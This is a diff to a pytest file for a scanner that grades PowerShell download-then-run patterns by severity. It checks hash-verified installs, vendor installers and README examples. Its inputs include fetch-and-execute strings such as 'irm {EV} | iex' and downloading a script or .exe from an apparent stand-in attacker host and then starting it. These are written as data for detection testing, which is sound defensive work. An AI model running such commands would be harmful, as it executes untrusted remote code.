@@ -518,19 +518,113 @@ def test_iex_of_a_subexpression_is_detected(line, want):
     assert [f.severity for f in _pipe(line, "lib/setup.ps1")] == [want], line
 
 
+RUNS = (PIPE, pipe_shell.DOWNLOADED_PROGRAM_RUN)
+
+
+def _runs(content: str, path: str) -> list[tuple[str, str]]:
+    findings, _p, _s = _scan_content(content + "\n", path)
+    return [("pipe" if f.name == PIPE else "program", f.severity)
+            for f in findings if f.name in RUNS]
+
+
 @pytest.mark.parametrize("content,want", [
-    (f"iwr {EV}.ps1 -OutFile x.ps1; Start-Process x.ps1", ["critical"]),
+    # a downloaded SCRIPT, then run: graded as the pipe it amounts to
+    (f"iwr {EV}.ps1 -OutFile x.ps1; Start-Process x.ps1", [("pipe", "critical")]),
     (f"iwr {EV}.ps1 -OutFile $env:TEMP\\i.ps1\nWrite-Host hi\n& $env:TEMP\\i.ps1",
-     ["critical"]),
+     [("pipe", "critical")]),
+    (f"iwr {EV}.cmd -OutFile s.cmd; cmd /c s.cmd", [("pipe", "critical")]),
+    (f"iwr {OFF} -OutFile i.ps1; .\\i.ps1", [("pipe", "high")]),
+    (f"iwr {OFF} -OutFile i.ps1; Start-Process powershell i.ps1", [("pipe", "high")]),
+    (f"iwr {OFF} -OutFile i.ps1; .\\i.ps1; irm {EV} | iex", [("pipe", "critical")]),
+    # a script whose hash or signature is checked first: one step lower, not the pipe
+    (f"iwr {EV}.ps1 -OutFile x.ps1\nif ((Get-FileHash x.ps1).Hash -ne $sum) {{ throw }}\n"
+     "& .\\x.ps1", [("program", "high")]),
+    (f"iwr {EV}.ps1 -OutFile x.ps1\n(Get-AuthenticodeSignature x.ps1).Status\n& .\\x.ps1",
+     [("program", "high")]),
+    # a downloaded PROGRAM: never the pipe; high from an unknown host
     (f'(New-Object Net.WebClient).DownloadFile("{EV}.exe", "x.exe")\nStart-Process x.exe',
-     ["critical"]),
-    (f"Invoke-WebRequest -Uri {EV}.msi -OutFile s.msi; msiexec /i s.msi", ["critical"]),
-    (f"iwr {OFF} -OutFile i.ps1; .\\i.ps1", ["high"]),
-    (f"iwr {OFF} -OutFile i.ps1; Start-Process powershell i.ps1", ["high"]),
-    (f"iwr {OFF} -OutFile i.ps1; .\\i.ps1; irm {EV} | iex", ["critical"]),
+     [("program", "high")]),
+    (f"Invoke-WebRequest -Uri {EV}.msi -OutFile s.msi; msiexec /i s.msi",
+     [("program", "high")]),
+    (f"iwr {EV}.exe -OutFile x.exe\n$h = Get-FileHash x.exe\nif ($h.Hash -ne $sum) {{ throw }}"
+     "\nStart-Process x.exe", [("program", "medium")]),
     # downloaded, never run: no finding
     (f"iwr {EV}.zip -OutFile x.zip; Expand-Archive x.zip", []),
     (f"iwr {EV}.ps1 -OutFile x.ps1\nGet-FileHash x.ps1", []),
 ])
 def test_download_then_run(content, want):
-    assert [f.severity for f in _pipe(content, "lib/setup.ps1")] == want, content
+    assert _runs(content, "lib/setup.ps1") == want, content
+
+
+# Ordinary Windows installer steps: quiet or medium, the same in every file type.
+VENDOR_PROGRAM_CASES = {
+    "python_exe_dockerfile": (
+        "Dockerfile",
+        "RUN powershell -Command Invoke-WebRequest https://www.python.org/ftp/python/3.12.0/"
+        "python-3.12.0-amd64.exe -OutFile python.exe; Start-Process python.exe -ArgumentList "
+        "'/quiet InstallAllUsers=1' -Wait; Remove-Item python.exe",
+        [("program", "medium")]),
+    "python_exe_hash": (
+        "setup.ps1",
+        "Invoke-WebRequest -Uri https://www.python.org/ftp/python/3.12.0/python-3.12.0-amd64.exe"
+        " -OutFile python.exe\n$h = (Get-FileHash python.exe -Algorithm SHA256).Hash\n"
+        "if ($h -ne $expected) { throw 'bad hash' }\n"
+        "Start-Process python.exe -ArgumentList '/quiet' -Wait",
+        [("program", "low")]),
+    "node_msi": (
+        "ci/install-node.ps1",
+        "Invoke-WebRequest https://nodejs.org/dist/v20.11.0/node-v20.11.0-x64.msi -OutFile "
+        "node.msi\nmsiexec /i node.msi /qn",
+        [("program", "medium")]),
+    "git_exe": (
+        "ci.ps1",
+        "iwr https://github.com/git-for-windows/git/releases/download/v2.43.0.windows.1/"
+        "Git-2.43.0-64-bit.exe -OutFile git.exe\n& .\\git.exe /VERYSILENT",
+        [("program", "medium")]),
+    "vscode": (
+        "ci.ps1",
+        "$url = 'https://update.code.visualstudio.com/latest/win32-x64-user/stable'\n"
+        "Invoke-WebRequest -Uri $url -OutFile vscode.exe\n"
+        "Start-Process -FilePath .\\vscode.exe -Args '/verysilent' -Wait",
+        [("program", "medium")]),
+    "rustup_init": (
+        "ci.ps1",
+        "Invoke-WebRequest https://win.rustup.rs/x86_64 -OutFile rustup-init.exe\n"
+        ".\\rustup-init.exe -y",
+        [("program", "medium")]),
+    "aws_cli_msiexec_url": (
+        "ci.ps1", "msiexec.exe /i https://awscli.amazonaws.com/AWSCLIV2.msi /qn", []),
+    "zip_expand": (
+        "ci.ps1",
+        "iwr https://example.org/tool.zip -OutFile tool.zip\n"
+        "Expand-Archive tool.zip -DestinationPath .\nStart-Process notepad", []),
+    "readme_prose_start": (
+        "README.md",
+        "Download it first:\n\n    iwr https://hf.co/cli/install.ps1 -OutFile install.ps1\n\n"
+        "Read install.ps1 before you start, then run it.", []),
+    "readme_inline_then_prose": (
+        "README.md",
+        "Download it first: `iwr https://get.example.org/setup.ps1 -OutFile setup.ps1`. "
+        "Open setup.ps1 in an editor and check it. Once you're happy, start a new shell.",
+        []),
+    "readme_inline_filename_is_a_mention": (
+        "README.md",
+        "1. Download:\n   ```powershell\n   Invoke-WebRequest -Uri \"https://get.example.org/"
+        "i.bat\" -OutFile \"i.bat\"\n   ```\n2. Run as administrator:\n"
+        "   - Right-click `i.bat`", []),
+    "archive_var_reassigned": (
+        ".github/workflows/ci.yml",
+        "        Invoke-WebRequest -Uri $url -OutFile $archive_name\n"
+        "        Expand-Archive -Path $archive_name -DestinationPath x\n"
+        "        $archive_name = \"ninja-win.zip\"", []),
+    "readme_fenced_run": (
+        "README.md",
+        f"```powershell\niwr {EV}.ps1 -OutFile setup.ps1\n& .\\setup.ps1\n```",
+        [("pipe", "critical")]),
+}
+
+
+@pytest.mark.parametrize("case", sorted(VENDOR_PROGRAM_CASES))
+def test_vendor_program_installs(case):
+    path, content, want = VENDOR_PROGRAM_CASES[case]
+    assert _runs(content, path) == want, case
